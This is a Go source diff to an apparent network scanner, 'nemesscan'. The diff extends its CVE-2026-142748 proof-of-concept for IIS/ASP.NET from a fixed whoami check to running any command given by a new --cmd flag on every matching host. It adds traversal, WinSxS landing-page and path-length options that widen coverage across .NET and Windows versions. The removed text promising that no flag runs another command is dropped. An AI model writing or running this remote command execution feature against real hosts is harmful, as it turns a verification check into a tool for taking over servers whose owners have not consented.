@@ -6,9 +6,11 @@ import (
 	"flag"
 	"fmt"
 	"io"
+	"os"
 	"strings"
 	"time"
 
+	"nemesscan/internal/poc"
 	"nemesscan/internal/scan"
 	"nemesscan/internal/targets"
 )
@@ -63,6 +65,7 @@ Usage:
   nemesscan --file targets.txt --port 80,443,8080
   nemesscan --target 192.0.2.10 --port 8080-8082 --json
   nemesscan --target 192.0.2.10 --poc enable
+  nemesscan --target 192.0.2.10 --poc enable --cmd "whoami /all"
 
 Targets are IP addresses or CIDR prefixes. A file has one target per line.
 Blank lines and lines starting with # are ignored. Every address in a prefix
@@ -92,12 +95,17 @@ exposure candidates in that report, not every closed port.
 Connections are direct. TLS certificate checks are disabled because targets
 are raw IP addresses; by default only a public GET / is sent.
 
---poc enable runs the CVE-2026-142748 verification chain: it starts whoami
-on the target and reads the account name back. The command is fixed; no flag
-runs another one. Only a complete account name marks the host affected, and
-without this switch the report has no affected value at all. This sends an
-exploit request; use it only on systems you own or are written-authorized to
-test.
+--poc enable runs the CVE-2026-142748 chain on each endpoint that looks like
+IIS with ASP.NET Framework. Without --cmd it runs whoami and marks the host
+affected only when a complete account name comes back. --cmd replaces whoami
+with another command and prints its stdout and stderr per host. The landing
+page is an ASP.NET page in WinSxS whose directory name depends on the .NET
+Framework build, so the embedded list covers .NET 2.0 through 4.8.1 on
+Windows 7 through 11 and ARM64; --winsxs or --winsxs-file replaces it. A deep
+webroot needs more --dots, a raised UrlSegmentMaxLength needs --max-segment,
+and a child application needs --base-path. Without --poc enable the report has
+no affected value and no command is sent. This sends an exploit request; use
+it only on systems you own or are written-authorized to test.
 
 Scan only systems you are allowed to test.
 
@@ -129,6 +137,17 @@ Scan only systems you are allowed to test.
 	openOnly := fs.Bool("open-only", false, "Accepted for compatibility; the text report already omits per-port lines")
 	assumeConfirmed := fs.Bool("assume-confirmed", false, "Count every exposure candidate as confirmed (test and lab runs only)")
 	pocMode := fs.String("poc", "", "Set to \"enable\" to run the whoami verification and fill affected")
+	pocCommand := fs.String("cmd", "", "Command to run on each matching host (needs --poc enable); empty runs whoami")
+	var winsxsSpecs []string
+	fs.Func("winsxs", "WinSxS landing directory or page path (repeatable); replaces the embedded list", func(s string) error {
+		winsxsSpecs = append(winsxsSpecs, s)
+		return nil
+	})
+	winsxsFile := fs.String("winsxs-file", "", "Read landing candidates from this file instead of the embedded list")
+	basePath := fs.String("base-path", "/", "Application virtual directory, for example /owa/auth")
+	dots := fs.Int("dots", 8, `"..." traversal segments (raise it for a deep webroot)`)
+	maxSegment := fs.Int("max-segment", 260, "http.sys UrlSegmentMaxLength (raise it if the target changed that registry value)")
+	readRetries := fs.Int("read-retries", 3, "PoC read-back attempts per landing page (1-10)")
 
 	if err := fs.Parse(args); err != nil {
 		if errors.Is(err, flag.ErrHelp) {
@@ -163,7 +182,24 @@ Scan only systems you are allowed to test.
 		return Config{}, &usageError{msg: err.Error()}
 	}
 
-	poc, err := parsePoc(*pocMode)
+	pocOn, err := parsePoc(*pocMode)
+	if err != nil {
+		return Config{}, &usageError{msg: err.Error()}
+	}
+	command := strings.TrimSpace(*pocCommand)
+	if command != "" && !pocOn {
+		return Config{}, &usageError{msg: "--cmd requires --poc enable"}
+	}
+	if *dots < 1 || *dots > 64 {
+		return Config{}, &usageError{msg: "dots must be between 1 and 64"}
+	}
+	if *maxSegment < 64 || *maxSegment > 4096 {
+		return Config{}, &usageError{msg: "max-segment must be between 64 and 4096"}
+	}
+	if *readRetries < 1 || *readRetries > 10 {
+		return Config{}, &usageError{msg: "read-retries must be between 1 and 10"}
+	}
+	pocConfig, err := buildPocConfig(winsxsSpecs, strings.TrimSpace(*winsxsFile), strings.TrimSpace(*basePath), *dots, *maxSegment, *readRetries)
 	if err != nil {
 		return Config{}, &usageError{msg: err.Error()}
 	}
@@ -191,9 +227,37 @@ Scan only systems you are allowed to test.
 			HTTPTimeout:     httpTimeout,
 			Concurrency:     *concurrency,
 			AssumeConfirmed: *assumeConfirmed,
-			Poc:             poc,
+			Poc:             pocOn,
+			PocCommand:      command,
+			PocConfig:       pocConfig,
 		},
 	}, nil
+}
+
+// buildPocConfig assembles the target assumptions. An explicit --winsxs or
+// --winsxs-file replaces the embedded landing list; the embedded list already
+// covers .NET Framework 2.0 through 4.8.1.
+func buildPocConfig(explicit []string, file, basePath string, dots, maxSegment, readRetries int) (poc.Config, error) {
+	cfg := poc.Config{
+		BasePath:    basePath,
+		Dots:        dots,
+		MaxSegment:  maxSegment,
+		ReadRetries: readRetries,
+	}
+	switch {
+	case len(explicit) > 0:
+		cfg.Candidates = poc.ParseCandidates(strings.Join(explicit, "\n"))
+	case file != "":
+		body, err := os.ReadFile(file)
+		if err != nil {
+			return poc.Config{}, fmt.Errorf("read winsxs file: %w", err)
+		}
+		cfg.Candidates = poc.ParseCandidates(string(body))
+		if len(cfg.Candidates) == 0 {
+			return poc.Config{}, fmt.Errorf("winsxs file %s has no candidates", file)
+		}
+	}
+	return cfg, nil
 }
 
 // parsePoc accepts only an explicit "enable". Any other value is a usage
